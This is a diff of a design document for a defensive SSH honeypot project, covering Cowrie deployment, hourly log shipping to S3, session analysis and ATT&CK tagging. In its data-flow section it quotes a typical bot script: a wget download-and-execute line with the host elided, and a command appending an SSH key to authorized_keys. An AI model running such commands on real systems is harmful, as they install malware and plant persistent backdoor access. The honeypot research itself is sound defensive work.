@@ -28,7 +28,7 @@ flowchart LR
 | Component | What it does | Where |
 |-----------|--------------|-------|
 | Honeypot | [Cowrie](https://github.com/cowrie/cowrie), pinned version, in Docker. A medium-interaction SSH/Telnet honeypot: it fakes a shell and a filesystem, records every login try, command and download, and never runs anything the attacker sends | One small EC2 instance (`t4g.micro`, ARM) in its own VPC |
-| Shipper | A cron job that copies the closed Cowrie JSON log files to S3 every hour | Same instance, instance role that can only `PutObject` under one prefix |
+| Shipper | A systemd timer that runs hourly: each closed daily log goes to S3 once, and today's growing log is re-sent | Same instance, instance role that can only `PutObject` under one prefix |
 | Log bucket | Raw logs and download hashes. Private, versioned, encrypted (SSE-S3), deleted after 90 days | S3 |
 | Pipeline | Python package `honeylab`: parse events, rebuild sessions, tag ATT&CK techniques, hash and classify downloads, group campaigns, enrich with ASN and country, redact, summarise | My laptop (no cloud compute) |
 | Report | Static HTML of aggregate charts and tables, safe to publish | `report/`, can go on GitHub Pages |
@@ -36,10 +36,10 @@ flowchart LR
 
 ## Data flow: one attack
 
-1. A bot connects to port 22. Cowrie (listening on 2222, port 22 forwarded by iptables) records the client version and key-exchange fingerprint (HASSH), then each username and password.
+1. A bot connects to port 22. Cowrie (listening on 2222 in its container, published on the host's port 22 by Docker) records the client version and key-exchange fingerprint (HASSH), then each username and password.
 2. Cowrie accepts some logins on purpose (its user list), so the bot reaches a fake shell and runs its script: `uname -a`, `cat /proc/cpuinfo`, `cd /tmp; wget http://…/x86; chmod +x x86; ./x86`, an `echo ssh-rsa … >> ~/.ssh/authorized_keys`.
 3. Cowrie's `wget` really fetches the file, so the sample's SHA-256 is recorded. The file isn't executed. The instance keeps the hash and size, then deletes the file within the hour.
-4. The shipper puts the hour's log in `s3://…/cowrie/YYYY/MM/DD/HH.json.gz`.
+4. Every hour the shipper puts today's log in `s3://…/cowrie/live/<instance>/cowrie.json.gz` (versioning keeps each copy), and each closed day once in `s3://…/cowrie/daily/<instance>/cowrie.json.<date>.gz`.
 5. On my laptop, `honeylab pull` fetches new logs. `honeylab build` turns events into sessions, sessions into incidents (tags, downloads, campaign id), and `honeylab report` writes the HTML.
 
 ## ATT&CK tagging (rules, not a model)
@@ -111,6 +111,7 @@ The plan is to collect for 2 to 4 weeks, then `terraform destroy`: about $5 to $
 7. **Static report, not a live dashboard.** It can be published (GitHub Pages) without running a server, and it only ever holds redacted aggregates. Streamlit stays in network-intrusion-detection.
 8. **Downloads: hash, then delete.** Samples are useful to other researchers, but keeping and sharing live malware is a risk I don't need for this project. Hashes can be looked up on public services by anyone.
 9. **The network-intrusion-detection model isn't plugged in yet.** It was trained on UNSW-NB15 flow features (from Argus and Bro), which Cowrie's logs don't have. Scoring live flows needs Zeek on the box and a feature mapping that covers only part of the model's inputs. That's a separate experiment, after B3 is finished.
+10. **Repeated events are expected and dropped on read** (day 3). The live log is re-sent hourly and its day is shipped again when it closes, so the reader drops any event identical to one already read (same sensor, session, type, time, source and fields). Simpler and safer than having the box track what it already sent.
 
 ## Plan
 
